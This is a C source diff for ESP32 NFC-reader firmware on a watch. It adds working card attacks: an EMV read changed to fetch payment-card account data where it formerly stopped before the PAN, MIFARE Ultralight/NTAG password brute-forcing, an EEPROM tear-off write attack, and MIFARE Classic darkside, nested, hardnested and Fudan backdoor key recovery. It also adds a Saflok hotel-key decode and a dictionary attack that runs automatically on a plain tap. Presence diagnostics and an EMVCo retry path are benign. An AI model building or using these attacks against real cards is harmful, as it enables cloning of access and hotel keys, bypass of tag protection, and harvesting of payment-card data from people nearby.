 static bool emv_read(nocsif_nfc_info_t *in)
 {
     uint8_t rx[264]; uint16_t rl = 0, sw = 0;
@@ -2596,32 +3782,53 @@ static bool emv_read(nocsif_nfc_info_t *in)
     ESP_LOGW(TAG, "EMV: PPSE SW=%04X len=%u", sw, rl);
     if (sw != 0x9000) { return false; }
 
-    uint16_t aidLen = 0;
-    const uint8_t *aidp = tlv_find(rx, rl, 0x4F, &aidLen);
-    if (!aidp || aidLen < 5 || aidLen > 16) { ESP_LOGW(TAG, "EMV: no AID (4F) in PPSE"); return false; }
-    uint8_t aid[16]; memcpy(aid, aidp, aidLen);
-    emv_scheme_from_aid(aid, aidLen, in->emv_scheme, sizeof in->emv_scheme);
-    ESP_LOGW(TAG, "EMV: AID %02X%02X%02X%02X%02X.. (%u B) scheme=%s",
-             aid[0], aid[1], aid[2], aid[3], aid[4], aidLen, in->emv_scheme);
-
-    /* 2) SELECT AID — the FCI carries the public Application Label (50) / Preferred Name (9F12). */
-    if (emv_apdu(0x00, 0xA4, 0x04, 0x00, aid, (uint8_t)aidLen, true, rx, sizeof rx, &rl, &sw) != ERR_NONE || sw != 0x9000) {
-        ESP_LOGW(TAG, "EMV: SELECT AID SW=%04X", sw);
-        return false;
-    }
-    uint16_t labLen = 0;
-    const uint8_t *lab = tlv_find(rx, rl, 0x50, &labLen);              /* Application Label        */
-    if (!lab || !labLen) { lab = tlv_find(rx, rl, 0x9F12, &labLen); }  /* Application Preferred Name */
-    if (lab && labLen) {
-        uint16_t c = (labLen < sizeof in->emv_label - 1) ? labLen : (uint16_t)(sizeof in->emv_label - 1);
-        memcpy(in->emv_label, lab, c); in->emv_label[c] = '\0';
+    /* Enumerate EVERY candidate application the PPSE advertises (tag 4F) — scheme-agnostic, so a
+     * Discover / D-PAS / domestic card is enumerated the same as Visa/MC — then SELECT each and read
+     * the one that answers. (The old path took only the first 4F, which skipped some cards.) */
+    emv_aid_ent_t cand[8];
+    uint8_t ncand = emv_collect_aids(rx, rl, cand, 8);
+    if (ncand == 0) { ESP_LOGW(TAG, "EMV: no AID (4F) in PPSE"); return false; }
+    in->emv_app_count = ncand;
+    for (uint8_t i = 0; i < ncand; i++) {
+        ESP_LOGW(TAG, "EMV: PPSE app %u/%u AID %02X%02X%02X%02X%02X.. (%u B)", i + 1, ncand,
+                 cand[i].aid[0], cand[i].aid[1], cand[i].aid[2], cand[i].aid[3], cand[i].aid[4], cand[i].len);
     }
 
-    /* Scheme (from the AID) completes the privacy-safe read. STOP here — no GPO, no READ RECORD, so
-     * the PAN / expiry / cardholder-name records are never fetched into RAM. */
-    in->emv_present = true;
-    ESP_LOGW(TAG, "EMV: scheme=%s label=%s present=1",
-             in->emv_scheme[0] ? in->emv_scheme : "-", in->emv_label[0] ? in->emv_label : "-");
+    /* 2) SELECT each candidate; read the one that answers. Record the card identity (scheme / label /
+     * AID / FCI tags) from whichever app yields the account data, else the first that SELECTs OK. */
+    bool identified = false;
+    for (uint8_t i = 0; i < ncand && !in->emv_full; i++) {
+        if (emv_apdu(0x00, 0xA4, 0x04, 0x00, cand[i].aid, cand[i].len, true, rx, sizeof rx, &rl, &sw) != ERR_NONE || sw != 0x9000) {
+            ESP_LOGW(TAG, "EMV: SELECT AID %u SW=%04X — skip", i + 1, sw);
+            continue;
+        }
+        /* FCI (holds Application Label 50 / 9F12, the FCI data objects, and the PDOL 9F38) stays in rx
+         * across emv_full_read, which only reads the PDOL out of it before issuing its own exchanges. */
+        bool had_full = in->emv_full;
+        emv_full_read(in, rx, rl);
+        if (!identified || (!had_full && in->emv_full)) {  /* prefer the app that returned account data */
+            identified = true;
+            memcpy(in->emv_aid, cand[i].aid, cand[i].len);
+            in->emv_aid_len = cand[i].len;
+            emv_scheme_from_aid(cand[i].aid, cand[i].len, in->emv_scheme, sizeof in->emv_scheme);
+            uint16_t labLen = 0;
+            const uint8_t *lab = tlv_find(rx, rl, 0x50, &labLen);
+            if (!lab || !labLen) { lab = tlv_find(rx, rl, 0x9F12, &labLen); }
+            if (lab && labLen) {
+                uint16_t c = (labLen < sizeof in->emv_label - 1) ? labLen : (uint16_t)(sizeof in->emv_label - 1);
+                memcpy(in->emv_label, lab, c); in->emv_label[c] = '\0';
+            } else { in->emv_label[0] = '\0'; }
+            uint16_t a5len = 0;
+            const uint8_t *a5 = tlv_find(rx, rl, 0xA5, &a5len);
+            if (a5 && a5len) { tlv_list_tags(a5, a5len, in->emv_fci_tags, 8, &in->emv_fci_tag_count); }
+            else             { tlv_list_tags(rx, rl, in->emv_fci_tags, 8, &in->emv_fci_tag_count); }
+            in->emv_present = true;
+        }
+    }
+    if (!in->emv_present) { return false; }   /* no candidate answered SELECT AID */
+
+    ESP_LOGW(TAG, "EMV: scheme=%s label=%s present=1 full=%d",
+             in->emv_scheme[0] ? in->emv_scheme : "-", in->emv_label[0] ? in->emv_label : "-", (int)in->emv_full);
     return true;
 }
 
@@ -3237,6 +4444,177 @@ static bool iclass_probe_read(bool mark_reading)
  * engine below; only sets in->magic_class. */
 static void magic_autodetect_gen1a(nocsif_nfc_info_t *in);
 
+/* ====================================================================================
+ * UL — MIFARE Ultralight / NTAG21x parallel path (nfc_ul.c). A protocol family separate from MIFARE
+ * Classic (no CRYPTO1). The attacks run on the worker like the Classic ones; here we adapt the
+ * ST25R3916 / RFAL primitives to the hardware-agnostic nocsif_ul_ops_t vtable that nfc_ul.c drives,
+ * and route the activated Type-2 tag to it from identify_and_read's Type-2 branch.
+ * ==================================================================================== */
+
+/* ops->xcvr — one ISO14443-3A reader transceive, standard framing (CRC + parity auto / stripped). */
+static int ul_ops_xcvr(void *ctx, const uint8_t *tx, uint16_t txlen,
+                       uint8_t *rx, uint16_t rxcap, uint16_t *rxout)
+{
+    (void)ctx;
+    if (s_reader == NULL) { return -1; }
+    uint16_t actLen = 0;
+    ReturnCode e = s_reader->rfalTransceiveBlockingTxRx((uint8_t *)tx, txlen, rx, rxcap, &actLen,
+                                                        (uint32_t)RFAL_TXRX_FLAGS_DEFAULT,
+                                                        rfalConvMsTo1fc(20));
+    if (rxout != NULL) { *rxout = actLen; }
+    return (e == ERR_NONE) ? 0 : -1;
+}
+
+/* ops->reselect — power-cycle the field + WUPA + SELECT the activated UID (back to fresh ACTIVE). */
+static int ul_ops_reselect(void *ctx)
+{
+    const rfalNfcDevice *dev = (const rfalNfcDevice *)ctx;
+    return (dev != NULL && nfca_fresh_select(dev)) ? 0 : -1;
+}
+
+/* ops->tear_write — transmit a T2T WRITE (0xA2) then cut the RF field `tear_us` after the command is
+ * fully on the air, interrupting the card's EEPROM program. Leaves the field OFF (caller reselects).
+ * BlockingTx returns the instant the command is sent and the chip is armed to receive — the precise
+ * moment to start the tear clock; we busy-wait the delay and drop the carrier. */
+static int ul_ops_tear_write(void *ctx, uint8_t page, const uint8_t data[4], uint32_t tear_us, int *acked)
+{
+    (void)ctx;
+    if (s_reader == NULL) { if (acked != NULL) { *acked = -1; } return -1; }
+    uint8_t  tx[6] = { 0xA2u, page, data[0], data[1], data[2], data[3] };
+    uint8_t  rx[8];
+    uint16_t rl = 0;
+    ReturnCode tr = s_reader->rfalTransceiveBlockingTx(tx, (uint16_t)sizeof tx, rx, (uint16_t)sizeof rx,
+                                                       &rl, (uint32_t)RFAL_TXRX_FLAGS_DEFAULT,
+                                                       rfalConvMsTo1fc(10));
+    if (tr != ERR_NONE) {
+        s_reader->rfalFieldOff();
+        if (acked != NULL) { *acked = -1; }
+        return -1;
+    }
+    if (tear_us > 0u) { esp_rom_delay_us(tear_us); }
+    s_reader->rfalFieldOff();
+    (void)s_reader->rfalTransceiveBlockingRx();   /* drain the dangling RX so RFAL returns to idle */
+    if (acked != NULL) { *acked = 0; }            /* we deliberately cut before confirming the ACK */
+    return 0;
+}
+
+static void ul_ops_logf(void *ctx, const char *line) { (void)ctx; ESP_LOGW(TAG, "UL: %s", line); }
+
+static nocsif_ul_ops_t ul_make_ops(const rfalNfcDevice *dev)
+{
+    nocsif_ul_ops_t ops;
+    ops.ctx        = (void *)dev;
+    ops.xcvr       = ul_ops_xcvr;
+    ops.reselect   = ul_ops_reselect;
+    ops.tear_write = ul_ops_tear_write;
+    ops.logf       = ul_ops_logf;
+    return ops;
+}
+
+/* Cancel predicate for the bounded brute / multi-cycle tear: the operator's cancel flag, or the run's
+ * wall-clock budget (so a bounded sweep can't hold the shared-SPI lock past a few seconds). */
+static int ul_cancel_cb(void *ctx)
+{
+    (void)ctx;
+    if (s_ul_cancel) { return 1; }
+    if (s_ul_deadline_us != 0 && esp_timer_get_time() > s_ul_deadline_us) { return 1; }
+    return 0;
+}
+
+/* Attack (a) — route a freshly-activated Type-2 tag to the PWD_AUTH recovery. Re-identifies + reads it
+ * through nfc_ul (the module read path) then walks the password candidates. */
+static void ul_pwd_run(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
+{
+    s_ul_pwd_req   = false;   /* one-shot */
+    s_ul_pwd_state = (int)NOCSIF_NFC_UL_RUNNING;
+    memset(&s_ul_pwd, 0, sizeof s_ul_pwd);
+
+    nocsif_ul_ops_t ops = ul_make_ops(dev);
+    /* Re-activate into a clean low-level ACTIVE state before the module path runs (the normal read
+     * above left the high-level poller mid-flow; everything here uses the low-level transceive that
+     * pairs with nfca_fresh_select). */
+    if (ops.reselect(ops.ctx) != 0) {
+        s_ul_pwd_state = (int)NOCSIF_NFC_UL_NOCARD;
+        snprintf(s_ul_pwd.msg, sizeof s_ul_pwd.msg, "Tag left the field before the run.");
+        publish_status("none"); publish_readout(s_ul_pwd.msg);
+        return;
+    }
+    nocsif_ul_ident_t id;
+    nocsif_ul_identify(&ops, &id);
+    snprintf(in->model, sizeof in->model, "%s", id.model);
+
+    /* Exercise the module read path (full page dump into the shared read image). */
+    if (ops.reselect(ops.ctx) == 0) {
+        uint16_t pr = 0;
+        s_dump_len = nocsif_ul_dump(&ops, &id, s_dump, s_dump_cap, &pr);
+        in->read_blocks = pr;
+    }
+
+    if (!id.supports_pwd) {
+        s_ul_pwd_state = (int)NOCSIF_NFC_UL_UNSUPPORTED;
+        snprintf(s_ul_pwd.msg, sizeof s_ul_pwd.msg, "%s has no 32-bit password (PWD_AUTH).", id.model);
+        publish_status("n/a");
+        publish_readout(s_ul_pwd.msg);
+        ESP_LOGW(TAG, "UL PWD: %s", s_ul_pwd.msg);
+        return;
+    }
+
+    /* Best-effort: note whether protection is actually armed (AUTH0 in CFG0 byte 3 < last page). */
+    if (id.cfg_page != 0) {
+        uint8_t c[2] = { 0x30u, id.cfg_page }, rx[16]; uint16_t rl = 0;
+        if (ops.reselect(ops.ctx) == 0 &&
+            ops.xcvr(ops.ctx, c, 2, rx, sizeof rx, &rl) == 0 && rl >= 4) {
+            s_ul_pwd.protection_off = (rx[3] >= (uint8_t)id.total_pages);
+        }
+    }
+
+    nocsif_ul_pwd_mode_t mode = s_ul_pwd_brute ? NOCSIF_UL_PWD_BRUTE : NOCSIF_UL_PWD_DICT;
+    s_ul_cancel      = false;
+    s_ul_deadline_us = esp_timer_get_time() + (int64_t)(s_ul_pwd_brute ? 8000000 : 4000000); /* 8s brute / 4s dict */
+    nocsif_ul_pwd_attack(&ops, mode, s_ul_brute_start, s_ul_brute_count, ul_cancel_cb, NULL, &s_ul_pwd);
+    s_ul_deadline_us = 0;
+
+    s_ul_pwd_state = (int)NOCSIF_NFC_UL_DONE;
+    publish_status(s_ul_pwd.found ? "pwd" : "no");
+    publish_readout(s_ul_pwd.msg);
+    ESP_LOGW(TAG, "UL PWD (%s): tried=%u/%u found=%d%s — %s",
+             s_ul_pwd_brute ? "brute" : "dict", (unsigned)s_ul_pwd.tried, (unsigned)s_ul_pwd.budget,
+             (int)s_ul_pwd.found, s_ul_pwd.protection_off ? " [AUTH0 off]" : "", s_ul_pwd.msg);
+}
+
+/* Attack (b) — route a freshly-activated Type-2 tag to the EEPROM tear-off. */
+static void ul_tear_run(const rfalNfcDevice *dev, nocsif_nfc_info_t *in)
+{
+    s_ul_tear_req   = false;   /* one-shot */
+    s_ul_tear_state = (int)NOCSIF_NFC_UL_RUNNING;
+    memset(&s_ul_tear, 0, sizeof s_ul_tear);
+
+    nocsif_ul_ops_t ops = ul_make_ops(dev);
+    /* Clean low-level ACTIVE state before the module path (see ul_pwd_run). */
+    if (ops.reselect(ops.ctx) != 0) {
+        s_ul_tear_state = (int)NOCSIF_NFC_UL_NOCARD;
+        snprintf(s_ul_tear.msg, sizeof s_ul_tear.msg, "Tag left the field before the run.");
+        publish_status("none"); publish_readout(s_ul_tear.msg);
+        return;
+    }
+    nocsif_ul_ident_t id;
+    nocsif_ul_identify(&ops, &id);
+    snprintf(in->model, sizeof in->model, "%s", id.model);
+
+    s_ul_cancel      = false;
+    s_ul_deadline_us = esp_timer_get_time() + (int64_t)10000000;   /* 10 s ceiling on the run */
+    nocsif_ul_tearoff(&ops, s_ul_tear_page, s_ul_tear_data, s_ul_tear_us, s_ul_tear_cycles,
+                      ul_cancel_cb, NULL, &s_ul_tear);
+    s_ul_deadline_us = 0;
+
+    s_ul_tear_state = (int)NOCSIF_NFC_UL_DONE;
+    publish_status(s_ul_tear.changed ? "tear" : "done");
+    publish_readout(s_ul_tear.msg);
+    ESP_LOGW(TAG, "UL tear: page=%u us=%u cycles=%u changed=%d matched=%d — %s",
+             s_ul_tear.page, (unsigned)s_ul_tear.tear_us, (unsigned)s_ul_tear.cycles,
+             (int)s_ul_tear.changed, (int)s_ul_tear.matched_write, s_ul_tear.msg);
+}
+
 static void identify_and_read(const rfalNfcDevice *dev)
 {
     nocsif_nfc_info_t *in = info_begin();
@@ -3301,19 +4679,39 @@ static void identify_and_read(const rfalNfcDevice *dev)
                 if (v[1] == 0x04) { ntag_counter_and_sig(in); }
             } else {
                 /* T6 — no GET_VERSION: a plain Ultralight, or an Ultralight-C (which has none).
-                 * Probe the UL-C 3DES AUTHENTICATE with the factory default key (health/clone hint). */
-                in->ulc_auth = ulc_auth_default_key();
+                 * Probe the UL-C 3DES AUTHENTICATE with the factory default, then the UL-C dictionary
+                 * (health / clone / known-key hint — never reveals or changes the key). */
+                in->ulc_auth = ulc_auth_probe(&in->ulc_key_idx);
                 if (in->ulc_auth != 0) { snprintf(in->model, sizeof in->model, "MIFARE Ultralight C"); }
             }
+            /* UL parallel path (nfc_ul): route a requested Ultralight / NTAG attack to the activated
+             * Type-2 tag — password (PWD_AUTH) recovery, or the EEPROM tear-off. Branches on the
+             * request flag exactly like the Classic family does above; the normal read stays untouched. */
+            if (s_ul_pwd_req)       { ul_pwd_run(dev, in); }
+            else if (s_ul_tear_req) { ul_tear_run(dev, in); }
         } else {                                         /* MIFARE Classic family */
             snprintf(in->standard, sizeof in->standard, "ISO14443-3A / MIFARE Classic");
             classify_classic_sak(sak, in);
-            if (s_autopwn_req)        { classic_autopwn(dev, in); }        /* TL18 autopwn: dict -> nested  */
+            if (s_fm11_req)           { classic_fm11_run(dev, in); }        /* Fudan FM11RF08S / FM11RF08 backdoor dump + static-nested (NONE => falls back to dictionary dump inside) */
+            else if (s_autopwn_req)        { classic_autopwn(dev, in); }        /* TL18 autopwn: dict -> nested  */
+            else if (s_darkside_rf_req)    { classic_darkside_run(dev, in); }   /* TL16 darkside, straight at card */
+            else if (s_hardnested_req){ classic_hardnested_collect(dev, in); } /* TL5 hardnested nonce collect */
             else if (s_nested_recover_req) { classic_nested_recover(dev, in); } /* TL3/TL4 nested key recovery  */
             else if (s_nested_req)    { classic_nested_probe(dev, in); }   /* TL1 nested feasibility probe */
             else {
                 classic_dump(dev, in);                            /* T7: dictionary-attack + block dump */
                 magic_autodetect_gen1a(in);                       /* RD23: gen1a backdoor badge (non-destructive) */
+                saflok_try(dev, in);                              /* #4: Saflok/dormakaba 1K decode (UID->key sector 0) */
+                /* AUTO-ESCALATE: a plain tap that opened >=1 sector but left locked sectors digs the big
+                 * (~2475-key) dictionary on JUST the gaps (bounded ~60 s, recovered sectors skipped), so a
+                 * card whose locked sectors use a common-but-non-default key opens on a tap instead of only
+                 * under the explicit Recover keys. The dug key is folded into the dictionary by the post-read
+                 * flush (do_read), so the next tap is instant. Needs an anchor (>=1 opened): a 0/N card is
+                 * non-standard and is left to the explicit autopwn (dict -> darkside -> nested). */
+                if (in->mf_sectors_found > 0 && in->mf_sectors_total > in->mf_sectors_found) {
+                    publish_readout("Locked sectors \xE2\x80\x94 deeper key search\xE2\x80\xA6");
+                    classic_dump(dev, in, true);                  /* big-dict gap-fill of the remaining sectors */
+                }
             }
         }
         break;
@@ -3424,6 +4822,188 @@ static void identify_and_read(const rfalNfcDevice *dev)
     ESP_LOGW(TAG, "=====================================================");
 }
 
+/* Hex a UID into a space-separated string (bounded). */
+static void uid_to_str(const uint8_t *uid, uint8_t len, char *out, size_t outsz)
+{
+    out[0] = 0;
+    for (uint8_t i = 0; i < len; i++) {
+        char b[4]; snprintf(b, sizeof b, "%02X%s", uid[i], (i + 1 < len) ? " " : "");
+        strncat(out, b, outsz - strlen(out) - 1);
+    }
+}
+
+/* W4b — bounded failure-path presence probe + card-detected indicator (extends the Wave-4-A NFC-A
+ * diagnostic to EVERY HF technology). The high-level rfalNfcDiscover state machine hides WHY a read
+ * failed: on a drop it just rolls the loop over, so the owner can't tell "weak coupling / nothing
+ * there" from "a card answered but I couldn't finish". When a read failed, drive each poller DIRECTLY
+ * once to capture the ground truth:
+ *   - NFC-A:  WUPA -> ATQA, anticollision -> UID/cascade/SAK (+random-UID, +ISO-DEP flags). Pins the
+ *             drop to detection vs anticollision vs ISO-DEP RATS/PPS activation.
+ *   - NFC-B:  ALLB_REQ (WUPB) -> SENSB_RES -> PUPI (task 1: "NFC-B card, UID …" beats silence).
+ *   - NFC-V:  Inventory -> 8-byte UID.
+ *   - NFC-F:  SENSF_REQ presence (FeliCa).
+ * Sets s_card_present (task 2) and surfaces the result on the Read screen via publish_readout:
+ * "Card detected (NFC-B) · UID … · couldn't complete the read" vs the normal "Place a tag …". Logs
+ * IDENTIFIERS ONLY (ATQA/SAK/UID/tech) — never card data — and leaves the field off (bounded-logging
+ * rule). Amplitude/phase loading was considered as a presence signal but this board's Measure
+ * Amplitude is unreliable for absolute loading (see the self-test notes), so a tech reply — definitive
+ * — is used instead. The caller throttles this to ~1/s so a card held in the field can't spam the bus. */
+static void nfc_presence_diag(int maxState)
+{
+    if (s_nfc == NULL || s_reader == NULL) { return; }
+
+    /* Own the field at the low level — drop whatever half-finished state the SM left behind. */
+    s_nfc->rfalNfcDeactivate(false);
+    for (int i = 0; i < 6; i++) { s_nfc->rfalNfcWorker(); vTaskDelay(pdMS_TO_TICKS(1)); }
+
+    s_nfc->rfalNfcaPollerInitialize();
+    s_reader->rfalFieldOff();
+    vTaskDelay(pdMS_TO_TICKS(6));
+    if (s_reader->rfalFieldOnAndStartGT() != ERR_NONE) {
+        ESP_LOGW(TAG, "scan diag: field-on failed");
+        return;
+    }
+
+    char rd[112];
+
+    /* ---- NFC-A ---- */
+    rfalNfcaSensRes sens;
+    if (s_nfc->rfalNfcaPollerCheckPresence(RFAL_14443A_SHORTFRAME_CMD_WUPA, &sens) == ERR_NONE) {
+        uint16_t atqa = (uint16_t)sens.anticollisionInfo | ((uint16_t)sens.platformInfo << 8);
+        bool           collPending = false;
+        rfalNfcaSelRes sel;  memset(&sel, 0, sizeof sel);
+        uint8_t        uid[RFAL_NFCA_CASCADE_3_UID_LEN]; memset(uid, 0, sizeof uid);
+        uint8_t        uidLen = 0;
+        ReturnCode cr = s_nfc->rfalNfcaPollerSingleCollisionResolution(1, &collPending, &sel, uid, &uidLen);
+        s_card_present = 1;
+        if (cr != ERR_NONE) {
+            ESP_LOGW(TAG, "scan diag: ATQA=%04X but ANTICOLLISION failed (err=%d) — SDD/cascade drop "
+                          "(random-UID churn or a cascade-level the poller rejected)", atqa, (int)cr);
+            snprintf(rd, sizeof rd, "Card detected (NFC-A, ATQA %04X) \xC2\xB7 anticollision failed \xC2\xB7 reposition", atqa);
+            publish_readout(rd);
+            s_reader->rfalFieldOff();
+            return;
+        }
+        char uidstr[3 * RFAL_NFCA_CASCADE_3_UID_LEN + 1];
+        uid_to_str(uid, (uidLen < RFAL_NFCA_CASCADE_3_UID_LEN) ? uidLen : RFAL_NFCA_CASCADE_3_UID_LEN, uidstr, sizeof uidstr);
+        int  cascade = (uidLen == 4) ? 1 : (uidLen == 7) ? 2 : (uidLen == 10) ? 3 : 0;
+        bool randUid = (uidLen == 4 && uid[0] == 0x08U);   /* ISO14443-3: single-size random UID marker */
+        bool isodep  = (sel.sak & 0x20U) != 0U;
+        ESP_LOGW(TAG, "scan diag: ATQA=%04X SAK=%02X UID[%u]=%s casc=%d%s%s coll=%d — anticollision+SELECT "
+                      "OK, so %s", atqa, sel.sak, uidLen, uidstr, cascade,
+                 randUid ? " RANDOM(08)" : "", isodep ? " ISO-DEP" : "", (int)collPending,
+                 isodep ? "the drop is at ISO-DEP RATS/PPS activation, NOT detection/anticollision"
+                        : "any drop is protocol-specific past SELECT");
+        snprintf(rd, sizeof rd, "Card detected (NFC-A%s) \xC2\xB7 UID %s \xC2\xB7 %s",
+                 isodep ? ", ISO-DEP" : "", uidstr,
+                 isodep ? "activation (RATS/PPS) failed" : "couldn't complete the read");
+        publish_readout(rd);
+        s_reader->rfalFieldOff();
+        return;
+    }
+
+    /* ---- NFC-B (ISO14443-B) ---- */
+    if (s_nfc->rfalNfcbPollerInitialize() == ERR_NONE) {
+        rfalNfcbSensbRes sensb;  memset(&sensb, 0, sizeof sensb);
+        uint8_t sensbLen = 0;
+        if (s_nfc->rfalNfcbPollerCheckPresence(RFAL_NFCB_SENS_CMD_ALLB_REQ, RFAL_NFCB_SLOT_NUM_1, &sensb, &sensbLen) == ERR_NONE
+            && sensbLen > 0) {
+            char uidstr[3 * RFAL_NFCB_NFCID0_LEN + 1];
+            uid_to_str(sensb.nfcid0, RFAL_NFCB_NFCID0_LEN, uidstr, sizeof uidstr);
+            s_card_present = 1;
+            ESP_LOGW(TAG, "scan diag: NFC-B present, PUPI=%s — ISO14443-B card (read not completed)", uidstr);
+            snprintf(rd, sizeof rd, "Card detected (NFC-B) \xC2\xB7 UID %s \xC2\xB7 couldn't complete the read", uidstr);
+            publish_readout(rd);
+            s_reader->rfalFieldOff();
+            return;
+        }
+    }
+
+    /* ---- NFC-V (ISO15693) ---- */
+    if (s_nfc->rfalNfcvPollerInitialize() == ERR_NONE) {
+        rfalNfcvInventoryRes inv;  memset(&inv, 0, sizeof inv);
+        if (s_nfc->rfalNfcvPollerCheckPresence(&inv) == ERR_NONE) {
+            char uidstr[3 * RFAL_NFCV_UID_LEN + 1];
+            uid_to_str(inv.UID, RFAL_NFCV_UID_LEN, uidstr, sizeof uidstr);
+            s_card_present = 1;
+            ESP_LOGW(TAG, "scan diag: NFC-V present, UID=%s — ISO15693 tag (read not completed)", uidstr);
+            snprintf(rd, sizeof rd, "Card detected (NFC-V) \xC2\xB7 UID %s \xC2\xB7 couldn't complete the read", uidstr);
+            publish_readout(rd);
+            s_reader->rfalFieldOff();
+            return;
+        }
+    }
+
+    /* ---- NFC-F (FeliCa) ---- */
+    if (s_nfc->rfalNfcfPollerInitialize(RFAL_BR_212) == ERR_NONE) {
+        if (s_nfc->rfalNfcfPollerCheckPresence() == ERR_NONE) {
+            s_card_present = 1;
+            ESP_LOGW(TAG, "scan diag: NFC-F present — FeliCa card (read not completed)");
+            publish_readout("Card detected (NFC-F, FeliCa) \xC2\xB7 couldn't complete the read");
+            s_reader->rfalFieldOff();
+            return;
+        }
+    }
+
+    /* Nothing answered any HF technology. */
+    s_card_present = 0;
+    ESP_LOGW(TAG, "scan diag: no reply on NFC-A/B/V/F (maxState=%d) — DETECTION: nothing in the field "
+                  "(weak coupling / card unpowered / unsupported tech)", maxState);
+    publish_readout("Place a tag against the front of the watch\xE2\x80\xA6");
+    s_reader->rfalFieldOff();
+}
+
+/* Wave-4-A — one extra discovery pass in EMVCo compliance mode, run ONLY when the NFC-Forum-mode pass
+ * saw a tag answer anticollision but could not finish activation (the picky payment-card signature:
+ * some US bank debit / Discover). EMVCo mode wakes the card with WUPA and is more tolerant during
+ * collision resolution (rfalNfcaPollerFullCollisionResolution relaxes CRC/framing/parity handling for
+ * EMV), so a card the strict NFC-Forum pass dropped can still activate here. On success the card is
+ * routed through the same tested identify_and_read() path, so the read proceeds normally. Bounded: a
+ * short window (the card is already present), A/B techs only, single device. Zero effect on the normal
+ * success path — this runs only after read_one's main pass already gave up. */
+static bool read_one_emv_pass(uint16_t durMs, bool mark_reading)
+{
+    if (s_nfc == NULL) { return false; }
+
+    /* Clear the half-finished activation from the NFC-Forum-mode pass before re-discovering. */
+    s_nfc->rfalNfcDeactivate(false);
+    for (int i = 0; i < 6; i++) { s_nfc->rfalNfcWorker(); vTaskDelay(pdMS_TO_TICKS(1)); }
+
+    uint16_t emvDur = (durMs > 400U) ? 400U : durMs;   /* card is already in the field — activate fast */
+
+    rfalNfcDiscoverParam disc;
+    memset(&disc, 0, sizeof disc);
+    disc.compMode      = RFAL_COMPLIANCE_MODE_EMV;
+    disc.techs2Find    = RFAL_NFC_POLL_TECH_A | RFAL_NFC_POLL_TECH_B;   /* payment cards are NFC-A/-B */
+    disc.totalDuration = emvDur;
+    disc.devLimit      = 1;
+    disc.nfcfBR        = RFAL_BR_212;                  /* unused (no TECH_F) but keep the field valid */
+    disc.notifyCb      = NULL;
+    if (s_nfc->rfalNfcDiscover(&disc) != ERR_NONE) { return false; }
+
+    bool found = false;
+    uint32_t deadline = xTaskGetTickCount() + pdMS_TO_TICKS((uint32_t)emvDur + 200U);
+    while ((int32_t)(xTaskGetTickCount() - deadline) < 0) {
+        s_nfc->rfalNfcWorker();
+        if ((int)s_nfc->rfalNfcGetState() == (int)RFAL_NFC_STATE_ACTIVATED) {
+            rfalNfcDevice *dev = NULL;
+            if (s_nfc->rfalNfcGetActiveDevice(&dev) == ERR_NONE && dev != NULL) {
+                if (mark_reading) {
+                    set_scan_state(NOCSIF_NFC_SCAN_READING);
+                    publish_status("read");
+                    publish_readout("Reading\xE2\x80\xA6");
+                }
+                ESP_LOGW(TAG, "scan: NFC-Forum-mode activation failed; EMVCo-mode retry ACTIVATED it");
+                identify_and_read(dev);
+                found = true;
+            }
+            break;
+        }
+        vTaskDelay(pdMS_TO_TICKS(2));
+    }
+    return found;
+}
+
 /* One universal discovery cycle (all HF techs). If a tag activates, gather it fully.
  * Returns true if a tag was activated. Assumes bring-up done + the SD lock held. */
 static bool read_one(uint16_t durMs, bool mark_reading)
@@ -3480,26 +5060,28 @@ static bool read_one(uint16_t durMs, bool mark_reading)
         found = iclass_probe_read(mark_reading);
     }
 
-    /* NocSif diag (throttled ~1/s). The two failure modes have DIFFERENT state signatures — do not
-     * confuse them (the old log called maxState==20 a "Type-4/EMV RATS failure", which is backwards):
-     *   - tech_seen  => a tag answered REQA/anticollision (reached POLL_COLAVOIDANCE..ACTIVATION,
-     *                   11..13) but we could not finish activation — the real ISO-DEP RATS / auth /
-     *                   anticollision failure (EMV/passport/keyed-tag signature).
-     *   - !tech_seen => the loop only ran POLL_TECHDETECT(10) then rolled to LISTEN_TECHDETECT(20):
-     *                   techsFound==NONE, i.e. NOTHING answered the field (no tag, weak coupling, or
-     *                   the card never powered up enough to reply — the EMV-on-this-antenna case). */
+    /* Wave-4-A hardening: a tag answered anticollision but NFC-Forum-mode activation failed
+     * (tech_seen) — the EMV/ISO-DEP payment-card signature (e.g. some US bank debit / Discover that
+     * never reach "Reading…"). Retry the whole discovery ONCE in EMVCo compliance mode, which is more
+     * tolerant during collision resolution. Only on this failure path; the tested identify flow reads
+     * the card normally on success. (maxPoll is still logged in the diag below if this also fails.) */
+    if (!found && tech_seen) {
+        found = read_one_emv_pass(durMs, mark_reading);
+    }
+
+    /* NocSif presence probe (throttled ~1/s). When a read still failed, drive each poller (NFC-A/B/V/F)
+     * directly to capture the ground truth the high-level state machine hides — tech / ATQA / SAK / UID
+     * / cascade / ISO-DEP — so the owner's next tap pins the drop to DETECTION, ANTICOLLISION, or
+     * (ISO-DEP) ACTIVATION, and so the Read screen shows "Card detected (type) · UID …" rather than
+     * silently waiting. Sets s_card_present. Leaves the field off; the throttle keeps a card held in the
+     * field from spamming the log or hogging the SD/SPI bus. */
     if (!found) {
         static uint32_t s_last_diag;
         uint32_t now = xTaskGetTickCount();
         if (s_last_diag == 0 || (int32_t)(now - s_last_diag) > (int32_t)pdMS_TO_TICKS(1000)) {
             s_last_diag = now;
-            if (tech_seen) {
-                ESP_LOGW(TAG, "scan: tag answered but activation FAILED (maxPoll=%d) "
-                              "— anticollision/ISO-DEP RATS/auth", maxPoll);
-            } else {
-                ESP_LOGW(TAG, "scan: no tag detected (maxState=%d) "
-                              "— nothing answered the field / weak coupling / card unpowered", maxState);
-            }
+            (void)maxPoll;                 /* state-machine phase is superseded by the live probe below */
+            nfc_presence_diag(maxState);
         }
     }
 
@@ -3537,6 +5119,15 @@ static void do_read(void)
         classic_nested_selftest();
         return;
     }
+    if (s_darkside_selftest_req) {      /* darkside (TL16) known-answer self-test — ~105 s pure compute, no lock.
+                                         * Runs here on the NFC worker (not inline on the bridge/LVGL task) so the
+                                         * long key search can never starve LVGL and trip the task-watchdog. */
+        s_darkside_selftest_req = false;
+        bool ok = nocsif_darkside_selftest();   /* logs its own "selftest: PASS/FAIL" over serial */
+        publish_readout(ok ? "darkside solver self-test: PASS" : "darkside solver self-test: FAIL");
+        publish_status(ok ? "ok" : "err");
+        return;
+    }
 
     bool selftest = s_selftest_req;
     s_selftest_req = false;
@@ -3555,12 +5146,25 @@ static void do_read(void)
     bool nested = s_nested_req;      /* consumed by identify_and_read during the scan; cleared below */
